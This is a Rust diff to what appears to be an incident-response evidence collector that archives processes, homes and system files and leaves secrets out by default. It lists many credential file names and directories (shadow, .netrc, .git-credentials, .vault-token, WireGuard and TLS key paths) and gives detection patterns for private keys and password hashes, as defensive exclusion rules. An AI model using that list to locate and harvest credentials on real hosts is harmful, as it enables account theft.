@@ -43,10 +43,10 @@ use sha1::Digest;
 
 use super::hash;
 use super::timeline::Timeline;
-use crate::fsys::{link_bytes, openat, untouched};
+use crate::fsys::{link_bytes, openat, rename_new, untouched};
 use crate::progress::{CANCELLED, go_on};
 use crate::security::Ctx;
-use crate::util::{fmt_bytes, iso_utc, now_epoch, plain_io, sanitize};
+use crate::util::{OUTPUT_MAX, fmt_bytes, iso_utc, now_epoch, plain_io, sanitize};
 
 /// What to collect, and for whom.
 #[derive(Clone, Debug, Default)]
@@ -98,13 +98,15 @@ const HASHED_EACH: u64 = 4 * GIB;
 /// The most of one file of a process under /proc, and of all processes of one account.
 const PROC_FILE: usize = 4 << 20;
 const PROC_EACH: u64 = 512 * MIB;
-/// The most copied of one home, and of all homes together.
+/// The most copied of one person's home, of a service's, and of all homes together.
 const HOME_EACH: u64 = 256 * MIB;
+const HOME_OF_SERVICE: u64 = 64 * MIB;
 const HOMES_MAX: u64 = 4 * GIB;
 /// The largest of the start files in a home; a history can be any size up to [`FILE_MAX`].
 const DOT_FILE: u64 = 16 * MIB;
-/// How much of a file's start is looked at for a private key.
-const START: u64 = 16 << 10;
+/// How much of a file is looked at for a private key and for password hashes: a key can stand behind a long
+/// chain of certificates.
+const START: u64 = MIB;
 
 /// The places of the disk that are copied: (what they are, directory, how many levels down, the most copied
 /// of it). The temporary files go first: they are the ones that get cleaned.
@@ -133,7 +135,8 @@ const HOME_DIRS: &[&str] = &[".ssh", ".config/systemd", ".config/autostart", ".l
 /// A name as it is shown and listed: bytes that aren't text, and characters that a terminal would act on,
 /// as \xff, so that the name can still be told from another one.
 fn shown(name: &[u8]) -> String {
-    let mut s = String::new();
+    const HEX: &[u8; 16] = b"0123456789abcdef";
+    let mut s = String::with_capacity(name.len());
     for c in name.utf8_chunks() {
         let text = c.valid();
         if sanitize(text) == text {
@@ -145,7 +148,8 @@ fn shown(name: &[u8]) -> String {
             }
         }
         for b in c.invalid() {
-            s.push_str(&format!("\\x{b:02x}"));
+            s.push_str("\\x");
+            s.extend([b >> 4, b & 15].map(|n| char::from(HEX[usize::from(n)])));
         }
     }
     s
@@ -383,6 +387,10 @@ impl Archive {
         let full = [self.top.as_bytes(), b"/", name].concat();
         let mut ext = Vec::new();
         if full.len() > 100 || !full.is_ascii() {
+            // a record is UTF-8 unless this says otherwise, and bsdtar takes the archive for damaged without it
+            if std::str::from_utf8(&full).is_err() {
+                ext.extend(pax("hdrcharset", b"BINARY"));
+            }
             ext.extend(pax("path", &full));
         }
         for (k, v, max) in [("uid", u64::from(ids.0), 0o777_7777), ("gid", u64::from(ids.1), 0o777_7777), ("size", size, 0o777_7777_7777u64)] {
@@ -470,7 +478,7 @@ impl Archive {
         // exactly as many bytes as the header says: a log grows while it is read, and one can be cut
         buf.truncate(size.min(START) as usize);
         let (mut sum, mut left, mut n, mut looked) = (sha2::Sha256::new(), size, buf.len(), 0u64);
-        buf.resize(1 << 16, 0);
+        buf.resize(n.max(1 << 16), 0);
         let cut = loop {
             sum.update(&buf[..n]);
             self.put(&buf[..n])?;
@@ -530,8 +538,18 @@ impl Archive {
         };
         if let Some(why) = self.over(m.len(), most, share, ROOM) {
             self.miss(&what, why);
-        } else if let Some(why) = secret(path, &b).filter(|_| !self.secrets) {
-            self.miss(&what, format!("{why}: only `secrets on` copies it"));
+        } else if let Some((why, hashed)) = secret(path, &b).filter(|_| !self.secrets) {
+            // what a file only seems to be can be made up to keep it out, so its checksum is noted. That of a
+            // file with a password in it isn't: whoever has the archive could try passwords against it
+            let sum = if hashed {
+                share.bytes -= m.len();
+                let sum = hash::sums_of(&mut io::Cursor::new(b).chain(f).take(m.len()), u64::MAX, [false, false, true], |_| Ok(()));
+                go_on()?;
+                sum.map(|s| format!(", SHA-256 {}", s.sha256)).unwrap_or_default()
+            } else {
+                String::new()
+            };
+            self.miss(&what, format!("{why} ({}{sum}): only `secrets on` copies it", fmt_bytes(m.len())));
         } else {
             let (_, cut) = self.copy(&mut f, &m, b, &[b"files", path].concat(), ROOM)?;
             share.bytes -= m.len();
@@ -750,8 +768,12 @@ const COMMANDS: &[(&str, &[&str])] = &[
     ("state/logins.txt", &["last", "-Fwx"]),
     ("state/refused-logins.txt", &["lastb", "-Fwx"]),
 ];
-/// Those whose answer has the command lines of processes and containers, with the passwords on them.
-const WITH_COMMAND_LINES: [&str; 3] = ["ps", "docker", "podman"];
+/// ps without its last column, the command lines, for a collection without secrets: ps joins the arguments, and
+/// where a password with a space in it ends can't be seen in that. processes.tsv has them, by their arguments.
+const PS: &[&str] = &["ps", "-eo", "pid,ppid,pgid,sid,uid,user,lstart,etimes,stat,nlwp,pcpu,rss,tty,comm", "--forest", "-ww"];
+/// Those whose answer has command lines, with the passwords on them: of containers, and of units that
+/// systemd-run made, which are described by theirs.
+const WITH_COMMAND_LINES: [&str; 3] = ["docker", "podman", "systemctl"];
 
 /// The kernel's own answers, for comparing with what the programs say: a rootkit has to lie in both.
 const KERNEL_FILES: &[&str] = &[
@@ -759,45 +781,126 @@ const KERNEL_FILES: &[&str] = &[
     "/proc/mounts", "/proc/cmdline", "/proc/version", "/proc/uptime", "/proc/loadavg", "/proc/meminfo", "/proc/swaps", "/proc/partitions", "/proc/interrupts", "/proc/sys/kernel/tainted", "/proc/sys/kernel/random/boot_id", "/sys/kernel/security/lsm",
 ];
 
-/// Password files by their names: hashes, or the passwords and tokens a program logs in with.
-const PASSWORDS: &[&str] = &[".pgpass", ".my.cnf", ".mylogin.cnf", ".netrc", ".git-credentials", ".npmrc", ".pypirc", ".s3cfg", ".smbcredentials", ".vault-token", "smbpasswd", "passdb.tdb", "chap-secrets", "pap-secrets", "ipsec.secrets", "debian.cnf", "sssd.conf"];
+/// Password files by their names: hashes, or the passwords and tokens a program logs in with. (Ubuntu's
+/// installer keeps its answers, the first account's hash among them, with its logs.)
+const PASSWORDS: &[&str] = &[
+    ".pgpass", ".my.cnf", ".mylogin.cnf", ".mysql_secret", ".netrc", ".git-credentials", ".npmrc", ".pypirc", ".s3cfg", ".smbcredentials", ".vault-token", ".google_authenticator", ".erlang.cookie", ".env", "smbpasswd", "passdb.tdb", "chap-secrets", "pap-secrets", "ipsec.secrets", "debian.cnf", "sssd.conf", "passwd.client",
+    "autoinstall-user-data",
+];
 /// The directories whose files are passwords or private keys.
 const SECRET_DIRS: &[&str] = &["/etc/ssl/private/", "/etc/pki/tls/private/", "/etc/letsencrypt/accounts/", "/etc/letsencrypt/keys/", "/etc/wireguard/", "/etc/NetworkManager/system-connections/"];
 /// How the hash in a line such as shadow(5)'s or .htpasswd's starts (crypt(5)).
 const HASHES: &[&str] = &["$1$", "$2a$", "$2b$", "$2y$", "$5$", "$6$", "$7$", "$y$", "$gy$", "$apr1$", "$argon2"];
 
-/// Why this file isn't copied unless secrets are asked for, by its path and by its first bytes; None for one
-/// that is. A name counts where programs look for passwords and keys, not in a temporary directory, where it
-/// would only keep a file out of the archive. What a file holds counts everywhere but in the logs and the
-/// histories: those record what others say, and a line in one mustn't keep it out.
-fn secret(path: &[u8], start: &[u8]) -> Option<&'static str> {
+/// Whether this is a file for passwords by its path. A name counts where programs look for them, not in a
+/// temporary directory, where anybody can choose it.
+pub(super) fn password_file(path: &str) -> bool {
+    let Some((dir, n)) = path.rsplit_once('/').filter(|_| !TEMPORARY.iter().any(|t| path.starts_with(t))) else { return false };
+    dir == "/etc" && (n.starts_with("shadow") || n.starts_with("gshadow")) || dir == "/etc/security" && n.starts_with("opasswd") || n.contains("htpasswd") || n.starts_with("sasl_passwd") || PASSWORDS.contains(&n) || crate::engine::secret_file(path)
+}
+
+/// Why this file isn't copied unless secrets are asked for, by its path and by what its first [`START`]
+/// bytes hold, and whether its checksum is noted; None for one that is copied. What a file holds counts
+/// everywhere but in the logs and the histories: those record what others say, and a line in one mustn't
+/// keep it out.
+fn secret(path: &[u8], start: &[u8]) -> Option<(&'static str, bool)> {
     let p = String::from_utf8_lossy(path);
     let (dir, n) = p.rsplit_once('/')?;
+    if password_file(&p) {
+        return Some(("a password file", false));
+    }
     if !TEMPORARY.iter().any(|t| p.starts_with(t)) {
-        if dir == "/etc" && (n.starts_with("shadow") || n.starts_with("gshadow")) || dir == "/etc/security" && n.starts_with("opasswd") || n.contains("htpasswd") || n.starts_with("sasl_passwd") || PASSWORDS.contains(&n) {
-            return Some("a password file");
-        }
         let private = n.starts_with("ssh_host_") || dir.ends_with("/.ssh") && n.starts_with("id_");
-        // a key named x.key can be a public one, which its first line says
-        let key = p.starts_with("/etc/") && n.ends_with(".key") && !start.starts_with(b"-----BEGIN ");
-        if private && !n.ends_with(".pub") || key || SECRET_DIRS.iter().any(|d| p.starts_with(d)) {
-            return Some("a private key or a password by its place and name");
+        // a file named x.key holds a public one if its first line says so
+        let public = || start.split(|b| *b == b'\n').next().map(String::from_utf8_lossy).is_some_and(|l| l.contains("PUBLIC KEY") || l.contains("CERTIFICATE"));
+        if private && !n.ends_with(".pub") || p.starts_with("/etc/") && n.ends_with(".key") && !public() || SECRET_DIRS.iter().any(|d| p.starts_with(d)) {
+            return Some(("a private key or a password by its place and name", false));
         }
     }
     // PKCS #12, Java's own key store, Kerberos keys: by their first byte too
     if [".p12", ".pfx", ".jks", ".keytab"].iter().any(|e| n.ends_with(e)) && matches!(start.first(), Some(0x30 | 0xfe | 0x05)) {
-        return Some("a store of private keys");
+        return Some(("a store of private keys", false));
     }
     if p.starts_with("/var/log/") || p.starts_with("/run/log/") || is_history(n) || start.starts_with(b"\x7fELF") {
         return None;
     }
     let text = String::from_utf8_lossy(start);
-    if crate::engine::is_private_key(&text) || text.contains("PRIVATE KEY BLOCK-----") {
-        return Some("it holds a private key");
+    if holds_key(&text) || holds_wireguard_key(&text, p.starts_with("/etc/netplan/")) {
+        Some(("it looks like it holds a private key", true))
+    } else if holds_hash(&text) {
+        Some(("it looks like it holds password hashes", true))
+    } else {
+        is_smb_login(&text).then_some(("it looks like the login of an SMB share", false))
     }
-    let account = |s: &str| !s.is_empty() && s.bytes().all(|b| b.is_ascii_alphanumeric() || b"._-@".contains(&b));
-    let hash = |l: &str| l.split_once(':').is_some_and(|(who, h)| account(who) && HASHES.iter().any(|k| h.starts_with(k)));
-    text.lines().any(hash).then_some("it holds password hashes")
+}
+
+/// The characters of base64, and of a key in hexadecimal.
+fn base64(c: char) -> bool {
+    c.is_ascii_alphanumeric() || "+/=".contains(c)
+}
+
+/// Whether a private key stands in the text: the line that begins one ([`crate::engine::is_private_key`]),
+/// and the key behind it, or at least the line that ends one. The first line alone is a mention, as in a
+/// script that looks for keys, and a comment with it must not keep a script out of the archive. In the
+/// middle of a line, as in JSON or between a script's quotes, it takes a whole line of the key.
+fn holds_key(text: &str) -> bool {
+    let line = |at: usize| text[at..].char_indices().nth(100).map_or(&text[at..], |(i, _)| &text[at..at + i]);
+    let ends = text.rmatch_indices("-----END ").find(|(i, _)| crate::engine::is_private_key(line(*i))).map_or(0, |(i, _)| i);
+    let key = |at: usize| {
+        // "-----BEGIN X PRIVATE KEY-----", and "---- BEGIN SSH2 ENCRYPTED PRIVATE KEY ----"
+        let (before, first) = (text[..at].trim_end_matches([' ', '-']).trim_end_matches([' ', '\t']), line(at));
+        let Some(n) = first.find("----").map(|i| first.len() - first[i..].trim_start_matches('-').len()) else { return false };
+        if !crate::engine::is_private_key(&first[..n]) {
+            return false;
+        }
+        let mut body = &text[at + n..];
+        while let Some(b) = body.strip_prefix("\\n").or_else(|| body.strip_prefix("\\r")).or_else(|| body.strip_prefix(char::is_whitespace)) {
+            body = b;
+        }
+        let key = body.split(|c| !base64(c)).next().unwrap_or("");
+        if !before.is_empty() && !before.ends_with('\n') {
+            return key.len() >= 40;
+        }
+        // "Proc-Type: 4,ENCRYPTED", "Comment: ..."
+        let header = body.split([':', '\n']).next().is_some_and(|n| body[n.len()..].starts_with(": ") && n.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-'));
+        at < ends || header || !key.is_empty() && body[key.len()..].chars().next().is_none_or(|c| c.is_whitespace() || c == '\\')
+    };
+    text.trim_start().starts_with("PuTTY-User-Key-File-") || text.match_indices("BEGIN ").any(|(i, _)| text[..i].trim_end_matches(' ').ends_with("----") && key(i))
+}
+
+/// Whether one of WireGuard's keys stands in the text, as systemd-networkd and wg(8) write them: a name, and 32
+/// bytes in base64. netplan has other names for them.
+fn holds_wireguard_key(text: &str, netplan: bool) -> bool {
+    let names: &[&str] = if netplan { &["privatekey", "presharedkey", "key", "private", "shared"] } else { &["privatekey", "presharedkey"] };
+    text.lines().filter_map(|l| l.split_once(['=', ':'])).any(|(name, v)| {
+        let v = v.split_whitespace().next().unwrap_or("").trim_matches(['"', '\'']);
+        v.len() == 44 && v.ends_with('=') && v.chars().all(base64) && names.iter().any(|n| name.trim_start_matches([' ', '\t', '-']).trim_end().eq_ignore_ascii_case(n))
+    })
+}
+
+/// Whether a password hash stands in the text, as in shadow(5), an .htpasswd, or a setting such as cloud-init's
+/// `passwd: $6$...`: one of the marks at the start of a word, a salt, and a hash as long as hashes are.
+fn holds_hash(text: &str) -> bool {
+    text.match_indices('$').any(|(i, _)| {
+        let word = &text[i..];
+        if text[..i].ends_with(|c: char| c.is_ascii_alphanumeric() || "$./".contains(c)) || !HASHES.iter().any(|k| word.starts_with(k)) {
+            return false;
+        }
+        let end = word.char_indices().take(512).find(|(_, c)| !(c.is_ascii_alphanumeric() || "$./+=,-_".contains(*c))).map_or(word.len(), |(n, _)| n);
+        let mut parts = word[..end].rsplit('$');
+        let hash = parts.next().and_then(|h| h.split(['=', ',', '-', '_']).next()).unwrap_or("");
+        hash.len() >= 20 && parts.count() >= 3
+    })
+}
+
+/// Whether it is what credentials= of an SMB mount names (mount.cifs(8)), wherever fstab(5) has it: a name
+/// and a password, and nothing else.
+fn is_smb_login(text: &str) -> bool {
+    let mut lines = text.lines().map(str::trim).filter(|l| !l.is_empty() && !l.starts_with('#')).map(|l| l.split_once('=').map_or("", |(n, _)| n.trim_end())).peekable();
+    let is = |n: &str, of: &[&str]| of.iter().any(|o| n.eq_ignore_ascii_case(o));
+    const PASSWORD: &[&str] = &["password", "pass", "password2"];
+    let mut has = false;
+    lines.peek().is_some() && lines.all(|n| { has |= is(n, PASSWORD); is(n, PASSWORD) || is(n, &["username", "user", "domain", "dom", "workgroup"]) }) && has
 }
 
 /// Whether a file of a home is the history of a shell or a console by its name.
@@ -859,8 +962,9 @@ struct Program {
     size: u64,
     /// Its file is gone, or it never had one.
     gone: bool,
-    /// Its SHA-256, once it was read to its end.
+    /// Its SHA-256, once it was read to its end, and its MD5 where dpkg has that one on record.
     sum: String,
+    md5: String,
     /// What became of it: copied whole, cut or left out, and why.
     fate: String,
 }
@@ -910,7 +1014,7 @@ fn running(secrets: bool) -> io::Result<(Vec<Row>, Vec<Program>)> {
             i
         });
         let cmd = crate::sys::proc::command_line(pid);
-        let cmd = if secrets { cmd } else { crate::report::process::line_without_secrets(&cmd) };
+        let cmd = if secrets { cmd } else { crate::report::process::shown_command(pid, &cmd) };
         let user = names.get(&uid).cloned().unwrap_or_else(|| uid.to_string());
         rows.push((format!("{pid}\t{}\t{user}\t{}\t{}\t{}\t{}", s.2, s.1, iso_utc(boot + s.6 / tck), shown(exe), if gone { "yes" } else { "" }), at, sanitize(&cmd)));
     }
@@ -957,8 +1061,9 @@ fn save_programs(a: &mut Archive, programs: &mut [Program], shares: &mut HashMap
     Ok(())
 }
 
-/// The table of the processes, with the checksum of each program: worked out here for the ones not copied yet.
-fn process_table(a: &mut Archive, rows: &[Row], programs: &mut [Program]) -> io::Result<()> {
+/// The table of the processes, with the checksum of each program: worked out here for the ones not copied
+/// yet, with their `md5` where it is asked for.
+fn process_table(a: &mut Archive, rows: &[Row], programs: &mut [Program], md5: bool) -> io::Result<()> {
     let began = now_epoch();
     let mut read: HashMap<u32, u64> = HashMap::new();
     for p in programs.iter_mut().filter(|p| p.sum.is_empty()) {
@@ -968,10 +1073,10 @@ fn process_table(a: &mut Archive, rows: &[Row], programs: &mut [Program]) -> io:
             continue;
         }
         *left -= p.size;
-        let sums = p.pids.iter().find_map(|pid| exe_of(*pid).ok()).map(|mut f| hash::sums_of(&mut f, p.size, [false, false, true], |_| Ok(())));
+        let sums = p.pids.iter().find_map(|pid| exe_of(*pid).ok()).map(|mut f| hash::sums_of(&mut f, p.size, [md5, false, true], |_| Ok(())));
         go_on()?;
         match sums {
-            Some(Ok(s)) => p.sum = s.sha256,
+            Some(Ok(s)) => (p.sum, p.md5) = (s.sha256, s.md5),
             Some(Err(e)) => a.miss(&format!("the checksum of {}", shown(&p.exe)), e.to_string()),
             None => {}
         }
@@ -1009,11 +1114,11 @@ fn process_files(a: &mut Archive, pids: &[i32], secrets: bool) -> io::Result<()>
         for l in ["exe", "cwd", "root"] {
             all.push_str(&format!("== {l} -> {}\n", to(&format!("/proc/{pid}/{l}"))));
         }
-        all.push_str("== fd\n");
-        for e in std::fs::read_dir(format!("/proc/{pid}/fd")).into_iter().flatten().flatten() {
-            let fd = e.file_name().to_string_lossy().into_owned();
-            all.push_str(&format!("{fd} -> {}\n", to(&format!("/proc/{pid}/fd/{fd}"))));
+        let (list, open, listed) = descriptors(Path::new(&format!("/proc/{pid}/fd")), PROC_FILE.min(share.bytes as usize))?;
+        if listed < open {
+            a.miss(&format!("the open files of process {pid}"), format!("it has {open}, and only {listed} of them are listed"));
         }
+        all.push_str(&format!("== fd{}\n{list}", if listed < open { " (its start)" } else { "" }));
         if let Ok((env, _)) = crate::sys::proc::strings(format!("/proc/{pid}/environ"), crate::sys::proc::ENV_MAX) {
             all.push_str(if secrets { "== environ\n" } else { "== environ (names only)\n" });
             for v in env.split(|b| *b == 0).filter(|v| !v.is_empty()) {
@@ -1030,10 +1135,51 @@ fn process_files(a: &mut Archive, pids: &[i32], secrets: bool) -> io::Result<()>
     Ok(())
 }
 
+/// What the descriptors in this directory lead to, up to `most` bytes of it; how many there are, and how many
+/// are listed. An account can open half a million of them, each on a path of 4096 bytes.
+fn descriptors(dir: &Path, most: usize) -> io::Result<(String, usize, usize)> {
+    let (mut list, mut open, mut listed) = (String::new(), 0, 0);
+    for e in std::fs::read_dir(dir).into_iter().flatten().flatten() {
+        go_on()?;
+        open += 1;
+        if list.len() < most {
+            let to = std::fs::read_link(e.path()).map(|p| shown(p.as_os_str().as_encoded_bytes())).unwrap_or_default();
+            list.push_str(&format!("{} -> {to}\n", e.file_name().to_string_lossy()));
+            listed += 1;
+        }
+    }
+    Ok((list, open, listed))
+}
+
+/// What a running program is known by here: its device and inode.
+type Id = (u64, u64);
+
+/// What is said of the programs that run, (which one, its path, its MD5, its SHA-256) of each: Ok: the
+/// package's own file, which isn't copied. Err: why it is copied: it belongs to no package, or it isn't
+/// what the package installed. (Written over in place, a file keeps its inode: only its content tells.)
+fn whose(ctx: &Ctx, asked: &[(Id, Vec<u8>, String, String)]) -> HashMap<Id, Result<String, String>> {
+    let mut out: HashMap<Id, Result<String, String>> = asked.iter().map(|(id, exe, ..)| (*id, package_of(ctx, exe, *id).map_err(String::from))).collect();
+    let owned: Vec<_> = asked.iter().filter_map(|x| Some((x, out.get(&x.0)?.clone().ok()?))).collect();
+    let files: Vec<(String, String)> = owned.iter().map(|((_, exe, ..), pkg)| (pkg.clone(), String::from_utf8_lossy(exe).into_owned())).collect();
+    for (((id, _, md5, sha256), pkg), sums) in owned.into_iter().zip(super::file::recorded(ctx, &files)) {
+        // by its length, the recorded checksum says which one it is
+        let mine = |s: &str| [md5, sha256].into_iter().find(|m| !m.is_empty() && m.len() == s.len());
+        let same: Vec<bool> = sums.iter().filter_map(|s| Some(mine(s)? == s)).collect();
+        out.insert(*id, if same.contains(&true) {
+            Ok(format!("a file of the package {pkg}, as it was installed"))
+        } else if same.is_empty() {
+            Ok(format!("a file of the package {pkg}; there is nothing on record to compare its content with"))
+        } else {
+            Err(format!("its content isn't what the package {pkg} installed"))
+        });
+    }
+    out
+}
+
 /// Whose file a running program is, for what is said of one that isn't copied: Ok(package). Err: why it is copied,
 /// since it belongs to none. The file of that name has to be the one that runs: a container has a file of its own
 /// under the same name.
-pub(crate) fn package_of(ctx: &Ctx, exe: &[u8], id: (u64, u64)) -> Result<String, &'static str> {
+pub(crate) fn package_of(ctx: &Ctx, exe: &[u8], id: Id) -> Result<String, &'static str> {
     let path = String::from_utf8_lossy(exe);
     if !std::fs::metadata(ctx.root.p(&path)).is_ok_and(|m| (m.dev(), m.ino()) == id) {
         return Err("it runs from another file system than this one's, as in a container, or its file was replaced");
@@ -1067,27 +1213,22 @@ pub fn collect(ctx: &Ctx, o: &Order, say: &dyn Fn(&str)) -> Result<Done, String>
     let packs = crate::util::which("gzip");
     let name = format!("{top}.tar{}", if packs { ".gz" } else { "" });
     // under another name until it is whole: a collection cut off by a power cut isn't taken for one
-    let (done, part) = (dir.join(&name), dir.join(format!("{name}.part")));
-    let shown = format!("{}/{name}", o.dir.trim_end_matches('/'));
+    let part = dir.join(format!("{name}.part"));
+    let shown = |name: &str| format!("{}/{name}", o.dir.trim_end_matches('/'));
     let write = |e: io::Error| match e.kind() {
-        io::ErrorKind::AlreadyExists => format!("{shown} is already there"),
+        io::ErrorKind::AlreadyExists => format!("{}.part is already there", shown(&name)),
         _ if e.to_string() == CANCELLED => "cancelled: nothing was kept".into(),
-        _ => format!("writing {shown}: {}", plain_io(&e.to_string())),
+        _ => format!("writing {}: {}", shown(&name), plain_io(&e.to_string())),
     };
     // a new file, for root's eyes only: never over another archive, never through a link
     let file = OpenOptions::new().append(true).create_new(true).mode(0o600).open(&part).map_err(write)?;
-    let mut a = Archive::new(file, packs, target, o, top);
+    let mut a = Archive::new(file, packs, target, o, top.clone());
     let mut finish = || -> io::Result<hash::Sums> {
         fill(ctx, o, say, &mut a, began)?;
         // on the disk before anybody is told that it is safe to go on
         a.file.sync_all()?;
         say("working out the archive's checksum");
-        let sums = hash::sums_of(&mut hash::open_quietly(&part)?, u64::MAX, [false, false, true], |_| Ok(()))?;
-        if done.exists() {
-            return Err(io::Error::from(io::ErrorKind::AlreadyExists));
-        }
-        std::fs::rename(&part, &done)?;
-        Ok(sums)
+        hash::sums_of(&mut hash::open_quietly(&part)?, u64::MAX, [false, false, true], |_| Ok(()))
     };
     let sums = match finish() {
         Ok(s) => s,
@@ -1098,6 +1239,14 @@ pub fn collect(ctx: &Ctx, o: &Order, say: &dyn Fn(&str)) -> Result<Done, String>
         }
     };
     // from here on there is an archive: whatever fails now, it and its checksum are told
+    let name = match settle(&a.target, &top, &name[top.len()..]) {
+        Ok(n) => n,
+        Err(e) => {
+            let kept = format!("{name}.part");
+            a.miss(&shown(&name), format!("the archive is whole, but it keeps the name {kept}: {e}"));
+            kept
+        }
+    };
     let _ = a.target.sync_all();
     let beside = dir.join(format!("{name}.sha256"));
     let line = format!("{}  {name}\n", sums.sha256);
@@ -1105,7 +1254,22 @@ pub fn collect(ctx: &Ctx, o: &Order, say: &dyn Fn(&str)) -> Result<Done, String>
     if let Err(e) = r {
         a.miss(&format!("{name}.sha256"), format!("the file with the archive's checksum couldn't be written ({e}): note the checksum yourself"));
     }
-    Ok(Done { archive: shown, sha256: sums.sha256, bytes: sums.bytes, members: a.members, missed: std::mem::take(&mut a.missed), seconds: now_epoch() - began })
+    Ok(Done { archive: shown(&name), sha256: sums.sha256, bytes: sums.bytes, members: a.members, missed: std::mem::take(&mut a.missed), seconds: now_epoch() - began })
+}
+
+/// Give the finished archive TOP.tar.gz.part its name, without the .part: which one. Where others can write
+/// to the directory, somebody can read off the name while this runs and take it, and that mustn't cost the
+/// evidence: the archive is TOP-2.tar.gz then, and so on.
+fn settle(dir: &File, top: &str, end: &str) -> io::Result<String> {
+    let part = CString::new(format!("{top}{end}.part"))?;
+    for n in 1..100 {
+        let name = if n == 1 { format!("{top}{end}") } else { format!("{top}-{n}{end}") };
+        match rename_new((dir, &part), (dir, &CString::new(name.as_str())?)) {
+            Err(e) if e.kind() == io::ErrorKind::AlreadyExists => {}
+            r => return r.map(|()| name),
+        }
+    }
+    Err(io::Error::other("the others are taken"))
 }
 
 /// Everything into the archive, in order. An error is one of writing, or that it was given up on.
@@ -1114,7 +1278,7 @@ fn fill(ctx: &Ctx, o: &Order, say: &dyn Fn(&str), a: &mut Archive, began: u64) -
     let me = if ctx.root.is_real() { exe_of(std::process::id() as i32).and_then(|mut f| hash::sums_of(&mut f, u64::MAX, [false, false, true], |_| Ok(()))).map(|s| s.sha256).unwrap_or_default() } else { "not worked out in a test".into() };
     let line = |v: &str| if v.trim().is_empty() { "not given".to_string() } else { sanitize(v.trim()) };
     let case = format!(
-        "Case                {}\nCollected by        {}\nWhy                 {}\nAccount             {}\nMachine             {}\nMachine ID          {}\nBoot ID             {}\nSystem              {}\nKernel              {}\nStarted (UTC)       {}\nStarted (local)     {}\nUp for              {} s\nProgram             ctrlpanel {}\nIts SHA-256         {me}\nSecrets             {}\n\nShell histories and logs are copied as they are, and can hold passwords somebody typed.\nnot-collected.tsv says what isn't in the archive, and why.\n\nTimes in this archive are UTC unless they say otherwise. volatile/time has what the clock's own\nkeeper says about its error. collection.log has every step, manifest.sha256 every member's checksum:\nafter unpacking, `sha256sum -c manifest.sha256` in the archive's directory checks them all.\n",
+        "Case                {}\nCollected by        {}\nWhy                 {}\nAccount             {}\nMachine             {}\nMachine ID          {}\nBoot ID             {}\nSystem              {}\nKernel              {}\nStarted (UTC)       {}\nStarted (local)     {}\nUp for              {} s\nProgram             ctrlpanel {}\nIts SHA-256         {me}\nSecrets             {}\n\nShell histories, logs and settings (/etc/fstab, a program's own files) are copied as they are, and can\nhold passwords somebody typed.\nnot-collected.tsv says what isn't in the archive, and why.\n\nTimes in this archive are UTC unless they say otherwise. volatile/time has what the clock's own\nkeeper says about its error. collection.log has every step, manifest.sha256 every member's checksum:\nafter unpacking, `sha256sum -c manifest.sha256` in the archive's directory checks them all.\n",
         line(&o.case),
         line(&o.examiner),
         line(&o.note),
@@ -1128,7 +1292,7 @@ fn fill(ctx: &Ctx, o: &Order, say: &dyn Fn(&str), a: &mut Archive, began: u64) -
         crate::util::fmt_stamp(began as i64),
         crate::sys::proc::uptime_secs(),
         env!("CARGO_PKG_VERSION"),
-        if o.secrets { "included: password files, private keys, environments" } else { "known password files, files with a private key, the values of environments and passwords on command lines are left out" },
+        if o.secrets { "included: password files, private keys, environments" } else { "left out: known password files, files that look like they hold a private key or password hashes (within\n                    their first MiB), the values of environments, and passwords on command lines where an option,\n                    a name or the program says that they are one. No such list is complete" },
     );
     say("network and processes");
     a.part("the case and the kernel's own tables", |a| {
@@ -1156,7 +1320,7 @@ fn fill(ctx: &Ctx, o: &Order, say: &dyn Fn(&str), a: &mut Archive, began: u64) -
             programs.iter_mut().filter(|p| !p.fate.is_empty()).for_each(|p| p.fate = "not copied: writing it failed".into());
         }
         a.part("the processes", |a| {
-            process_table(a, &rows, &mut programs)?;
+            process_table(a, &rows, &mut programs, ctx.family == crate::distro::Family::Debian)?;
             process_files(a, &pids_of(&rows), o.secrets)
         })?;
         a.part("what the machine says about itself", |a| {
@@ -1181,18 +1345,18 @@ fn fill(ctx: &Ctx, o: &Order, say: &dyn Fn(&str), a: &mut Archive, began: u64) -
         Ok(())
     })?;
     if ctx.root.is_real() {
-        say("the running programs that no package installed");
-        a.part("the running programs that no package installed", |a| {
-            let asked: Vec<_> = programs.iter().filter(|p| p.fate.is_empty()).map(|p| (p.id, p.exe.clone())).collect();
-            let whose = ask(ctx, move |c| asked.into_iter().map(|(id, exe)| (id, package_of(c, &exe, id))).collect::<HashMap<_, _>>())?.unwrap_or_default();
-            save_programs(a, &mut programs, &mut shares, &|p| whose.get(&p.id).and_then(|w| w.as_ref().err()).map(|w| w.to_string()), &exe_of)?;
+        say("the running programs that aren't as a package installed them");
+        a.part("the running programs that aren't as a package installed them", |a| {
+            let asked: Vec<_> = programs.iter().filter(|p| p.fate.is_empty()).map(|p| (p.id, p.exe.clone(), p.md5.clone(), p.sum.clone())).collect();
+            let whose = ask(ctx, move |c| whose(c, &asked))?.unwrap_or_default();
+            save_programs(a, &mut programs, &mut shares, &|p| whose.get(&p.id).and_then(|w| w.clone().err()), &exe_of)?;
             let mut t = String::from("PIDS\tPROGRAM\tSIZE\tSHA256\tIN THIS ARCHIVE\n");
             for p in &programs {
                 let pids: Vec<String> = p.pids.iter().take(20).map(|p| p.to_string()).collect();
                 let more = if p.pids.len() > 20 { format!(" and {} more", p.pids.len() - 20) } else { String::new() };
                 let fate = match whose.get(&p.id) {
                     _ if !p.fate.is_empty() => p.fate.clone(),
-                    Some(Ok(pkg)) => format!("not copied: a file of the package {pkg}"),
+                    Some(Ok(own)) => format!("not copied: {own}"),
                     _ => format!("not copied: {BROKE}"),
                 };
                 t.push_str(&format!("{}{more}\t{}\t{}\t{}\t{}\n", pids.join(" "), shown(&p.exe), p.size, p.sum, sanitize(&fate)));
@@ -1243,8 +1407,8 @@ fn fill(ctx: &Ctx, o: &Order, say: &dyn Fn(&str), a: &mut Archive, began: u64) -
         }
         say("the homes' start files and histories");
         let mut homes_left = HOMES_MAX;
-        for h in homes(ctx) {
-            let mut share = Share::of(HOME_EACH.min(homes_left));
+        for (h, most) in homes(ctx) {
+            let mut share = Share::of(most.min(homes_left));
             let had = share.bytes;
             a.part(&h, |a| a.tree(ctx, &h, 8, &mut share, &of_home))?;
             homes_left -= had - share.bytes;
@@ -1294,11 +1458,13 @@ fn pids_of(rows: &[Row]) -> Vec<i32> {
     rows.iter().filter_map(|(l, ..)| l.split('\t').next()?.parse().ok()).collect()
 }
 
-/// The homes to copy from, each once, and none that lies in a place that is copied anyway: a file twice in the
-/// archive looks like one that was added.
